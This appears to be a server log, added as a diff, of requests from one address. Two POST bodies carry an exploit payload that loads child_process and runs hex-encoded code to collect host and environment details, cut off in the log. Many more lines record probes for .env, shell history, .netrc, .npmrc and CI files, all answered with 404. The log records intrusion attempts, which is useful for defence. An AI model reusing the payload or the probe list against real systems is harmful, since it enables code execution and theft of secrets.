@@ -1,0 +1,723 @@
+[2026-12-09 00:00:11.081] [INFO] [SessionAuth] POST / from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 00:00:11.081] [INFO] [RestApi] POST / [body=--------------------------bissa_cve_boundary
+ Content-Disposition: form-data; name="0"
+ 
+ {"then": "$1:__proto__:then", "status": "resolved_model", "reason": -1, "value": "{\"then\": \"$B0\"}", "_response": {"_prefix": "var reject_bridge = arguments[1]; (Promise.all([Function('return import(\"node:child_process\")')(), Function('return import(\"node:zlib\")')()]).then(([cp, zlib]) => {    return new Promise((resolve, reject) => {        try {            var user_code = global[String.fromCharCode(66,117,102,102,101,114)].from('0a286173796e632066756e6374696f6e28297b0a636f6e7374206f733d617761697420696d706f727428276f7327293b636f6e73742066733d617761697420696d706f72742827667327293b636f6e737420706174683d617761697420696d706f727428277061746827293b0a636f6e737420726561643d2870293d3e7b7472797b72657475726e2066732e7265616446696c6553796e6328702c277574663827293b7d63617463682865297b72657475726e2027273b7d7d3b0a636f6e7374206578697374733d2870293d3e7b7472797b66732e61636365737353796e632870293b72657475726e20747275653b7d63617463682865297b72657475726e2066616c73653b7d7d3b0a636f6e7374207772697461626c653d2870293d3e7b7472797b66732e61636365737353796e6328702c66732e636f6e7374616e74732e575f4f4b293b72657475726e20747275653b7d63617463682865297b72657475726e2066616c73653b7d7d3b0a6c6574206377643d272f273b7472797b6377643d70726f636573732e63776428297c7c272f273b7d63617463682865297b7d636f6e737420686f6d653d2866756e6374696f6e28297b7472797b72657475726e206f732e686f6d6564697228297d63617463682865297b72657475726e20272f726f6f74277d7d2928293b0a6c657420637075733d5b5d3b6c6574206d656d3d303b6c657420706c6174666f726d3d276c696e7578273b7472797b637075733d6f732e6370757328297c7c5b5d3b7d63617463682865297b7d7472797b6d656d3d6f732e746f74616c6d656d28297c7c303b7d63617463682865297b7d7472797b706c6174666f726d3d6f732e706c6174666f726d28297c7c276c696e7578273b7d63617463682865297b7d0a6c657420757365723d27756e6b6e6f776e273b7472797b757365723d6f732e75736572496e666f28292e757365726e616d653b7d63617463682865297b757365723d70726f636573732e656e762e555345527c7c27756e6b6e6f776e273b7d0a6c657420656e765f74...<truncated>] -> 404 in 0ms
+[2026-12-09 00:12:51.868] [INFO] [SessionAuth] POST / from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 00:12:51.869] [INFO] [RestApi] POST / [body=--------------------------bissa_cve_boundary
+ Content-Disposition: form-data; name="0"
+ 
+ {"then": "$1:__proto__:then", "status": "resolved_model", "reason": -1, "value": "{\"then\": \"$B0\"}", "_response": {"_prefix": "var reject_bridge = arguments[1]; (Promise.all([Function('return import(\"node:child_process\")')(), Function('return import(\"node:zlib\")')()]).then(([cp, zlib]) => {    return new Promise((resolve, reject) => {        try {            var user_code = global[String.fromCharCode(66,117,102,102,101,114)].from('0a286173796e632066756e6374696f6e28297b0a636f6e7374206f733d617761697420696d706f727428276f7327293b636f6e73742066733d617761697420696d706f72742827667327293b636f6e737420706174683d617761697420696d706f727428277061746827293b0a636f6e737420726561643d2870293d3e7b7472797b72657475726e2066732e7265616446696c6553796e6328702c277574663827293b7d63617463682865297b72657475726e2027273b7d7d3b0a636f6e7374206578697374733d2870293d3e7b7472797b66732e61636365737353796e632870293b72657475726e20747275653b7d63617463682865297b72657475726e2066616c73653b7d7d3b0a636f6e7374207772697461626c653d2870293d3e7b7472797b66732e61636365737353796e6328702c66732e636f6e7374616e74732e575f4f4b293b72657475726e20747275653b7d63617463682865297b72657475726e2066616c73653b7d7d3b0a6c6574206377643d272f273b7472797b6377643d70726f636573732e63776428297c7c272f273b7d63617463682865297b7d636f6e737420686f6d653d2866756e6374696f6e28297b7472797b72657475726e206f732e686f6d6564697228297d63617463682865297b72657475726e20272f726f6f74277d7d2928293b0a6c657420637075733d5b5d3b6c6574206d656d3d303b6c657420706c6174666f726d3d276c696e7578273b7472797b637075733d6f732e6370757328297c7c5b5d3b7d63617463682865297b7d7472797b6d656d3d6f732e746f74616c6d656d28297c7c303b7d63617463682865297b7d7472797b706c6174666f726d3d6f732e706c6174666f726d28297c7c276c696e7578273b7d63617463682865297b7d0a6c657420757365723d27756e6b6e6f776e273b7472797b757365723d6f732e75736572496e666f28292e757365726e616d653b7d63617463682865297b757365723d70726f636573732e656e762e555345527c7c27756e6b6e6f776e273b7d0a6c657420656e765f74...<truncated>] -> 404 in 0ms
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Validating 14 categories from database
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'ENE' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'NAT' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'WBL' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'KLI' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'GEN' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'MIT' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'FIN' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'WRK' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'REV' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'ITD' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'SOF' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.162] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'BHP' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.163] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'PMO' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.163] [INFO] [Taxonomy] ValidateFileIDsAsync: Category 'KOM' has valid FileId (valid until 2026-12-09)
+[2026-12-09 01:44:32.163] [INFO] [Taxonomy] ValidateFileIDsAsync: All files valid, no changes needed
+[2026-12-09 03:13:40.005] [INFO] [SessionAuth] GET / from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.005] [INFO] [RestApi] GET / [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.020] [INFO] [SessionAuth] GET /kxs-1796786020003190813-nonexistent from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.020] [INFO] [RestApi] GET /kxs-1796786020003190813-nonexistent [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.035] [INFO] [SessionAuth] GET /.github/workflows/deploy.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.035] [INFO] [RestApi] GET /.github/workflows/deploy.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.049] [INFO] [SessionAuth] GET /.circleci/config.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.050] [INFO] [RestApi] GET /.circleci/config.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.064] [INFO] [SessionAuth] GET /.github/workflows/main.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.064] [INFO] [RestApi] GET /.github/workflows/main.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.078] [INFO] [SessionAuth] GET /.github/workflows/build.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.078] [INFO] [RestApi] GET /.github/workflows/build.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.092] [INFO] [SessionAuth] GET /.github/workflows/production.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.092] [INFO] [RestApi] GET /.github/workflows/production.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.106] [INFO] [SessionAuth] GET /.travis.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.106] [INFO] [RestApi] GET /.travis.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.120] [INFO] [SessionAuth] GET /.drone.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.120] [INFO] [RestApi] GET /.drone.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.133] [INFO] [SessionAuth] GET /.github/workflows/ci.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.134] [INFO] [RestApi] GET /.github/workflows/ci.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.147] [INFO] [SessionAuth] GET /.github/workflows/release.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.148] [INFO] [RestApi] GET /.github/workflows/release.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.161] [INFO] [SessionAuth] GET /.gitlab-ci.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.161] [INFO] [RestApi] GET /.gitlab-ci.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.174] [INFO] [SessionAuth] GET /bitbucket-pipelines.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.174] [INFO] [RestApi] GET /bitbucket-pipelines.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.188] [INFO] [SessionAuth] GET /azure-pipelines.yml from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.188] [INFO] [RestApi] GET /azure-pipelines.yml [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.201] [INFO] [SessionAuth] GET /.bash_history from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.202] [INFO] [RestApi] GET /.bash_history [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.215] [INFO] [SessionAuth] GET /.zsh_history from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.215] [INFO] [RestApi] GET /.zsh_history [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.229] [INFO] [SessionAuth] GET /root/.bash_history from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.229] [INFO] [RestApi] GET /root/.bash_history [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.243] [INFO] [SessionAuth] GET /root/.zsh_history from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.243] [INFO] [RestApi] GET /root/.zsh_history [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.258] [INFO] [SessionAuth] GET /home/user/.bash_history from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.258] [INFO] [RestApi] GET /home/user/.bash_history [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.272] [INFO] [SessionAuth] GET /.netrc from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.273] [INFO] [RestApi] GET /.netrc [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.287] [INFO] [SessionAuth] GET /root/.netrc from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.287] [INFO] [RestApi] GET /root/.netrc [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.301] [INFO] [SessionAuth] GET /.npmrc from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.301] [INFO] [RestApi] GET /.npmrc [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.315] [INFO] [SessionAuth] GET /root/.npmrc from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.316] [INFO] [RestApi] GET /root/.npmrc [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.330] [INFO] [SessionAuth] GET /.pypirc from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.330] [INFO] [RestApi] GET /.pypirc [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.344] [INFO] [SessionAuth] GET /.bashrc from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.344] [INFO] [RestApi] GET /.bashrc [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.358] [INFO] [SessionAuth] GET /.zshrc from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.358] [INFO] [RestApi] GET /.zshrc [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.371] [INFO] [SessionAuth] GET /.profile from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.372] [INFO] [RestApi] GET /.profile [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.386] [INFO] [SessionAuth] GET /root/.bashrc from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.386] [INFO] [RestApi] GET /root/.bashrc [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.400] [INFO] [SessionAuth] GET /root/.profile from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.400] [INFO] [RestApi] GET /root/.profile [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.414] [INFO] [SessionAuth] GET /deploy.sh from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.415] [INFO] [RestApi] GET /deploy.sh [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.429] [INFO] [SessionAuth] GET /deploy.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.429] [INFO] [RestApi] GET /deploy.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.443] [INFO] [SessionAuth] GET /build.sh from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.443] [INFO] [RestApi] GET /build.sh [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.457] [INFO] [SessionAuth] GET /ci.sh from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.457] [INFO] [RestApi] GET /ci.sh [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.471] [INFO] [SessionAuth] GET /ecosystem.config.js from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.471] [INFO] [RestApi] GET /ecosystem.config.js [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.484] [INFO] [SessionAuth] GET /ecosystem.config.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.485] [INFO] [RestApi] GET /ecosystem.config.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.499] [INFO] [SessionAuth] GET /scripts/deploy.sh from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.499] [INFO] [RestApi] GET /scripts/deploy.sh [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.513] [INFO] [SessionAuth] GET /package.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.513] [INFO] [RestApi] GET /package.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.527] [INFO] [SessionAuth] GET /package-lock.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.528] [INFO] [RestApi] GET /package-lock.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.542] [INFO] [SessionAuth] GET /npm-shrinkwrap.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.542] [INFO] [RestApi] GET /npm-shrinkwrap.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.556] [INFO] [SessionAuth] GET /app/package.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.556] [INFO] [RestApi] GET /app/package.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.570] [INFO] [SessionAuth] GET /app/package-lock.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.571] [INFO] [RestApi] GET /app/package-lock.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.585] [INFO] [SessionAuth] GET /frontend/package.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.585] [INFO] [RestApi] GET /frontend/package.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.599] [INFO] [SessionAuth] GET /frontend/package-lock.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.599] [INFO] [RestApi] GET /frontend/package-lock.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.614] [INFO] [SessionAuth] GET /backend/package.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.614] [INFO] [RestApi] GET /backend/package.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.628] [INFO] [SessionAuth] GET /backend/package-lock.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.628] [INFO] [RestApi] GET /backend/package-lock.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.642] [INFO] [SessionAuth] GET /server/package.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:40.643] [INFO] [RestApi] GET /server/package.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:40.657] [INFO] [SessionAuth] GET /api/package.json - Request headers dump begin
+[2026-12-09 03:13:40.657] [INFO] [SessionAuth]   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...
+[2026-12-09 03:13:40.657] [INFO] [SessionAuth] GET /api/package.json - Request headers dump end
+[2026-12-09 03:13:40.657] [INFO] [SessionAuth] GET /api/package.json from 172.18.0.1 - No token provided, delaying 2000ms before aborting
+[2026-12-09 03:13:41.108] [INFO] [SessionAuth] GET /web/package.json from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.108] [INFO] [SessionAuth] GET /.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.109] [INFO] [SessionAuth] GET /.env.live from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.109] [INFO] [SessionAuth] GET /.env.preprod from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.109] [INFO] [RestApi] GET /web/package.json [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.109] [INFO] [SessionAuth] GET /core/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.110] [INFO] [RestApi] GET /core/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.110] [INFO] [SessionAuth] GET /.env.preview from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.110] [INFO] [RestApi] GET /.env.preprod [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.109] [INFO] [RestApi] GET /.env.live [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.111] [INFO] [SessionAuth] GET /.env.stage from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.111] [INFO] [RestApi] GET /.env.stage [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.110] [INFO] [SessionAuth] GET /.env.production.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.109] [INFO] [RestApi] GET /.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 1ms
+[2026-12-09 03:13:41.111] [INFO] [RestApi] GET /.env.preview [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.111] [INFO] [RestApi] GET /.env.production.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 1ms
+[2026-12-09 03:13:41.112] [INFO] [SessionAuth] GET /server/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.112] [INFO] [RestApi] GET /server/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.122] [INFO] [SessionAuth] GET /src/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.122] [INFO] [RestApi] GET /src/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.124] [INFO] [SessionAuth] GET /admin/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.124] [INFO] [RestApi] GET /admin/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.124] [INFO] [SessionAuth] GET /old/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.124] [INFO] [RestApi] GET /old/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.125] [INFO] [SessionAuth] GET /staging/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.125] [INFO] [RestApi] GET /staging/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.125] [INFO] [SessionAuth] GET /.env.production from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.125] [INFO] [SessionAuth] GET /.env.local from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.125] [INFO] [RestApi] GET /.env.local [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.125] [INFO] [RestApi] GET /.env.production [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.127] [INFO] [SessionAuth] GET /.env.prod from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.127] [INFO] [RestApi] GET /.env.prod [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.129] [INFO] [SessionAuth] GET /.env.development from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.129] [INFO] [RestApi] GET /.env.development [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.129] [INFO] [SessionAuth] GET /.env.backup from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.129] [INFO] [RestApi] GET /.env.backup [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.135] [INFO] [SessionAuth] GET /.env.bak from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.136] [INFO] [RestApi] GET /.env.bak [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.139] [INFO] [SessionAuth] GET /.env.save from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.139] [INFO] [RestApi] GET /.env.save [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.139] [INFO] [SessionAuth] GET /api/.env - Request headers dump begin
+[2026-12-09 03:13:41.139] [INFO] [SessionAuth]   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...
+[2026-12-09 03:13:41.140] [INFO] [SessionAuth] GET /api/.env - Request headers dump end
+[2026-12-09 03:13:41.140] [INFO] [SessionAuth] GET /api/.env from 172.18.0.1 - No token provided, delaying 2000ms before aborting
+[2026-12-09 03:13:41.140] [INFO] [SessionAuth] GET /backend/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.140] [INFO] [SessionAuth] GET /api/.env.production - Request headers dump begin
+[2026-12-09 03:13:41.140] [INFO] [SessionAuth] GET /web/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.141] [INFO] [RestApi] GET /backend/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.141] [INFO] [SessionAuth] GET /html/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.141] [INFO] [RestApi] GET /web/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.142] [INFO] [RestApi] GET /html/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
+[2026-12-09 03:13:41.142] [INFO] [SessionAuth]   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...
+[2026-12-09 03:13:41.143] [INFO] [SessionAuth] GET /api/.env.production - Request headers dump end
+[2026-12-09 03:13:41.143] [INFO] [SessionAuth] GET /api/.env.production from 172.18.0.1 - No token provided, delaying 2000ms before aborting
+[2026-12-09 03:13:41.143] [INFO] [SessionAuth] GET /site/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.143] [INFO] [SessionAuth] GET /laravel/.env from 172.18.0.1 - Not an API path, allowing request
+[2026-12-09 03:13:41.143] [INFO] [RestApi] GET /site/.env [headers=[User-Agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) Apple...]] -> 404 in 0ms
